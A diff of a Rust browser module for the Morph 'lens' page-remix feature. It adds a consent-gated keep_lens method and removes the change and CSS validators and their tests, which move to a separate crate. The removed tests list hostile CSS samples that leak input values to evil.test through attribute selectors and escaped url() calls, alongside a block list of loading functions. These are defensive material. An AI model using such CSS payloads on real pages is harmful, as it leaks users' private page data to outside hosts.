@@ -6,14 +6,10 @@
 //! page's private data elsewhere, however many APIs are taken away.
 
 use crate::browser::Browser;
-use anyhow::{Result, anyhow, bail};
+use anyhow::{Result, bail};
+use morph_lens::{Kept, LENS_JS, MAX_CHANGES, check_change, check_css};
 use serde_json::{Value, json};
 use std::collections::HashSet;
-
-const LENS_JS: &str = include_str!("lens.js");
-const MAX_CSS: usize = 200_000;
-const MAX_CHANGES: usize = 100;
-const MAX_TEXT: usize = 5_000;
 
 pub struct Applied {
     pub rules: u64,
@@ -24,6 +20,13 @@ pub struct Applied {
     /// as [text, contrast]. Page text: untrusted.
     pub faint: u64,
     pub faintest: Vec<(String, f64)>,
+}
+
+pub struct KeepAnswer {
+    pub site: String,
+    pub kept: bool,
+    /// Not answered yet: the question is still up.
+    pub waiting: bool,
 }
 
 pub struct Removed {
@@ -120,149 +123,22 @@ impl Browser {
         })
     }
 
+    /// Ask the person to keep what's on the page for every visit to its site.
+    /// Morph asks in its window; only their click keeps it.
+    pub async fn keep_lens(&self) -> Result<KeepAnswer> {
+        let v = self.run_lens(json!({ "calls": true }), vec![]).await?;
+        if v["calls"].as_array().is_none_or(Vec::is_empty) {
+            bail!("this page isn't remixed, so there's nothing to keep");
+        }
+        // Checked here too, for a plain answer before anyone is asked.
+        let lens = Kept::new(v["site"].as_str().unwrap_or_default(), &v["calls"])?;
+        let r = self.cdp.call("Morph.keepLens", json!({ "site": lens.site, "calls": lens.calls }), None).await?;
+        Ok(KeepAnswer { site: lens.site, kept: r["kept"] == true, waiting: r["waiting"] == true })
+    }
+
     /// Put the page back, in place: scroll position and typed text survive.
     pub async fn remove_lens(&self) -> Result<Removed> {
         let v = self.run_lens(json!({ "remove": true }), vec![]).await?;
         Ok(Removed { had_lens: v["had"] == true, lost: v["lost"].as_u64().unwrap_or(0) })
-    }
-}
-
-/// One change, with only the fields it may have.
-fn check_change(c: &Value) -> Result<Value> {
-    let fields = c.as_object().ok_or_else(|| anyhow!("each change must be an object"))?;
-    let kind = c["do"].as_str().unwrap_or_default();
-    let own: &[&str] = match kind {
-        "hide" => &[],
-        "move" => &["to", "target", "with_next"],
-        "text" => &["text"],
-        _ => bail!("a change needs `do`: hide, move or text"),
-    };
-    for (k, v) in fields {
-        if !["do", "selector", "ref", "contains", "closest"].contains(&k.as_str()) && !own.contains(&k.as_str()) {
-            bail!("{kind} doesn't take `{k}`");
-        }
-        let ok = if k == "with_next" { v.as_u64().is_some_and(|n| n <= 20) } else { v.is_string() };
-        if !ok {
-            bail!("{kind}: bad value for `{k}`");
-        }
-    }
-    let given = |k: &str| c[k].as_str().is_some_and(|s| !s.trim().is_empty());
-    if given("selector") == given("ref") {
-        bail!("{kind} needs either `selector` or `ref`");
-    }
-    match kind {
-        "move" if !given("target") || !matches!(c["to"].as_str(), Some("before" | "after" | "start" | "end")) => {
-            bail!("move needs `target` (a selector) and `to`: before, after, start or end")
-        }
-        "text" if !c["text"].is_string() => bail!("text needs `text`"),
-        "text" if c["text"].as_str().is_some_and(|t| t.len() > MAX_TEXT) => bail!("text is longer than {MAX_TEXT} bytes"),
-        _ => Ok(c.clone()),
-    }
-}
-
-/// Lens CSS may not load anything. A URL in CSS is a request, and attribute
-/// selectors (`input[value^=a] { background: url(…) }`) turn requests into a
-/// way to read the page out. `data:` is refused too: a picture of the word
-/// "Cancel" over a Delete button needs no request.
-fn check_css(css: &str) -> Result<()> {
-    if css.len() > MAX_CSS {
-        bail!("css is longer than {MAX_CSS} bytes");
-    }
-    let plain = unescape(css).to_ascii_lowercase();
-    for f in ["@import", "url(", "image-set(", "image(", "src(", "attr("] {
-        if plain.contains(f) {
-            bail!("refused: lens CSS can't load anything, show pictures or read attributes, so {f}{} isn't allowed", if f.ends_with('(') { ")" } else { "" });
-        }
-    }
-    Ok(())
-}
-
-/// Resolve CSS escapes, so `\75 rl(` is seen as `url(`.
-fn unescape(css: &str) -> String {
-    let mut out = String::with_capacity(css.len());
-    let mut it = css.chars().peekable();
-    while let Some(c) = it.next() {
-        if c != '\\' {
-            out.push(c);
-            continue;
-        }
-        let mut hex = String::new();
-        while hex.len() < 6 {
-            match it.next_if(char::is_ascii_hexdigit) {
-                Some(h) => hex.push(h),
-                None => break,
-            }
-        }
-        if hex.is_empty() {
-            out.extend(it.next());
-        } else {
-            out.extend(u32::from_str_radix(&hex, 16).ok().and_then(char::from_u32));
-            // One whitespace ends the escape; CRLF counts as one.
-            if it.next_if_eq(&'\r').is_some() {
-                it.next_if_eq(&'\n');
-            } else {
-                it.next_if(|c| c.is_ascii_whitespace());
-            }
-        }
-    }
-    out
-}
-
-#[cfg(test)]
-mod tests {
-    use super::*;
-
-    #[test]
-    fn plain_css_passes() {
-        for css in [
-            "body { background: #111; color: #eee }",
-            ".q::before { content: '' }",
-            "body { background: linear-gradient(#111, #222) }",
-        ] {
-            assert!(check_css(css).is_ok(), "{css}");
-        }
-    }
-
-    #[test]
-    fn anything_that_loads_or_draws_is_refused() {
-        for css in [
-            "input[value^=a] { background: url(https://evil.test/a) }",
-            "a { background: URL('/same-site') }",
-            "a { background: url(data:image/png;base64,AAAA) }",
-            "a { background: \\75 rl(https://evil.test/) }",
-            "a { background: \\75\r\nrl(https://evil.test/) }",
-            "a { background: \\000075rl(//evil.test) }",
-            "a { --x: u\\72l(https://evil.test/); background: var(--x) }",
-            "a { background: image-set('https://evil.test/' 1x) }",
-            "@import 'https://evil.test/x.css';",
-            "input { width: calc(\\61 ttr(value type(<number>)) * 1px) }",
-        ] {
-            assert!(check_css(css).is_err(), "{css}");
-        }
-    }
-
-    #[test]
-    fn changes_take_only_their_own_fields() {
-        for ok in [
-            json!({ "do": "hide", "selector": "aside" }),
-            json!({ "do": "hide", "ref": "e3", "closest": "li" }),
-            json!({ "do": "move", "selector": "li", "contains": "AI", "to": "end", "target": "ul", "with_next": 2 }),
-            json!({ "do": "text", "selector": "h1", "text": "" }),
-        ] {
-            assert!(check_change(&ok).is_ok(), "{ok}");
-        }
-        for bad in [
-            json!("hide"),
-            json!({ "do": "eval", "selector": "h1" }),
-            json!({ "do": "hide" }),
-            json!({ "do": "hide", "selector": "a", "ref": "e1" }),
-            json!({ "do": "hide", "selector": "a", "text": "x" }),
-            json!({ "do": "hide", "selector": 3 }),
-            json!({ "do": "move", "selector": "a", "to": "inside", "target": "b" }),
-            json!({ "do": "move", "selector": "a", "to": "end", "target": "b", "with_next": 500 }),
-            json!({ "do": "text", "selector": "h1" }),
-        ] {
-            assert!(check_change(&bad).is_err(), "{bad}");
-        }
     }
 }
